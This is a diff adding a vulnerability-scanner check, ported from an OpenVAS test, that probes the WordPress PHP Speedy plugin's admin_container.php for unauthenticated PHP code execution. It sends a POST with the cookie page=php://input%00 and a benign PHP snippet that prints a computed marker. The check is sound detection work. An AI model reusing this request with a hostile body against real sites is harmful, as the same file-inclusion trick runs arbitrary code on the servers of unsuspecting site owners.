@@ -1,0 +1,81 @@
+# WordPress PHP Speedy plugin — PHP code execution through admin_container.php (page cookie)
+#
+# libs/php_speedy/view/admin_container.php of the PHP Speedy WP plugin includes the file named by the page
+# cookie; the value php://input followed by a null byte makes it include the request body, which runs as PHP.
+#
+# Detection (QoD 97, intrusive: the server runs one print statement, nothing is written): under the web root,
+# /wordpress, /wp and /blog, POST <dir>/wp-content/plugins/php_speedy_wp/libs/php_speedy/view/admin_container.php
+# with the cookie page=php://input%00 and the body <?php print "NOCTIS".(A*B); ?> (A, B random) must return
+# NOCTIS<A*B>. Only a server that runs the PHP computes the product, so a page that reflects the body (which
+# holds the factors, not their product) is not reported.
+#
+# Ported from OpenVAS/Greenbone NVT 2011/gb_wordpress_php_speedy_plugin_code_exec_vuln.nasl (GPL-2.0-only);
+# same request. Deviation (benign proof): the NASL posts phpinfo() and matches its output; this feed prints a
+# computed marker instead.
+uid: 310e1d97-f445-4e4b-93d9-2fefb87f3610
+name: "WordPress PHP Speedy plugin admin_container.php PHP code execution"
+description: |
+  The admin_container.php script of the PHP Speedy plugin for WordPress includes the file named by the page
+  cookie. With the value php://input the request body is included and run as PHP, which gives remote code
+  execution without authentication.
+
+  This check posts a small PHP snippet that prints the product of two random numbers, with the page cookie set
+  to php://input, to the plugin path under the usual WordPress locations. The issue is reported when the reply
+  holds the product, which only a server running the PHP can compute. Nothing is written to the target.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.30
+tags: [wordpress, php-speedy, code-execution, rce, php, intrusive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  # OpenVAS/Greenbone NASL 2011/gb_wordpress_php_speedy_plugin_code_exec_vuln.nasl (GPL-2.0-only)
+  - "https://www.securityfocus.com/bid/50058"
+
+steps:
+  - id: gen-marker
+    action: script
+    store_as: sc
+    code: |
+      let a = rand_int(1000, 9999);
+      let b = rand_int(1000, 9999);
+      let body = "<?php print \"NOCTIS\".(" + a + "*" + b + "); ?>";
+      #{ want: "NOCTIS" + (a * b), body: body, len: body.len() }
+
+  - id: init-run
+    action: set_var
+    var_name: run
+    var_value: {connected: false, banner: ""}
+    loop:
+      var: dir
+      over: ["", "/wordpress", "/wp", "/blog"]
+
+  - id: inject
+    action: tcp_connect
+    port: "{{port}}"
+    send: "POST {{dir}}/wp-content/plugins/php_speedy_wp/libs/php_speedy/view/admin_container.php HTTP/1.1\r\nHost: {{target_host}}\r\nContent-Type: application/x-www-form-urlencoded\r\nCookie: page=php://input%00\r\nContent-Length: {{sc.len}}\r\nConnection: close\r\n\r\n{{sc.body}}"
+    timeout_secs: 10
+    store_as: run
+
+  - id: verdict
+    action: script
+    store_as: v
+    code: |
+      #{ ok: run.connected && type_of(run.banner) == "string" && stridx(run.banner, sc.want) >= 0 }
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "WordPress PHP Speedy plugin admin_container.php PHP code execution"
+        description: "A request to the PHP Speedy plugin's admin_container.php with the cookie page=php://input and a PHP snippet as body returned the product of two random numbers computed by the server: remote PHP code runs without authentication."
+        remediation: "Remove or update the PHP Speedy plugin to a release that no longer includes the page cookie value, and review the site for compromise."
+        confidence_delta: 0.65
+        qod: 97
+        evidence: "POST {{dir}}/wp-content/plugins/php_speedy_wp/libs/php_speedy/view/admin_container.php with cookie page=php://input%00 returned {{sc.want}}"
+      stop: true
